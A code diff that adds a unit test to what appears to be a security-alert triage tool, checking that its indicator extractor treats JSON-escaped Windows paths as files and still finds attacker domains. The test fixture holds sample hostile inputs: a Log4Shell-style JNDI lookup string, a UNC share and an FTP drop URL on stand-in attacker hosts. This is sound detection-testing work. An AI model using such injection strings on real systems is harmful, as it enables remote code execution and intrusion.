@@ -86,6 +86,20 @@ def test_triage_text_yields_only_real_domains():
     }
 
 
+def test_json_escaped_windows_paths_are_files_not_hosts():
+    """Triage text carries the decoded fields as JSON, which doubles every
+    backslash: C:\\WINDOWS\\System32\\chcp.com read like a UNC host, so chcp.com
+    (Windows' code page tool) went to TI, came back listed, and was web-blocked
+    for every alert about a command line that ran it. A UNC path stays a host,
+    raw or JSON-escaped."""
+    fields = {"CommandLine": r'C:\WINDOWS\System32\cmd.exe /d /s /c ""C:\WINDOWS\System32\chcp.com" 65001 >nul',
+              "Root": r"C:\chcp.com", "Share": r"\\files.attacker.com\share",
+              "Payload": "${jndi:ldap://jndi.attacker.net/a} ftp://drop.attacker.org/x"}
+    for text in (json.dumps(fields), "\n".join(fields.values())):
+        found = {i.value.lower() for i in extract_iocs(text) if i.type.value == "domain"}
+        assert found == {"files.attacker.com", "jndi.attacker.net", "drop.attacker.org"}, text
+
+
 def test_threat_iocs_drop_extracted_non_domains_but_keep_domain_fields():
     extracted = [{"type": "domain", "value": v} for v in ("event.action", "user.name", "process.pid", "c2.example")]
     fields = {"dns.question.name": "dc01.corp.lan", "destination.domain": "c2.bazar"}
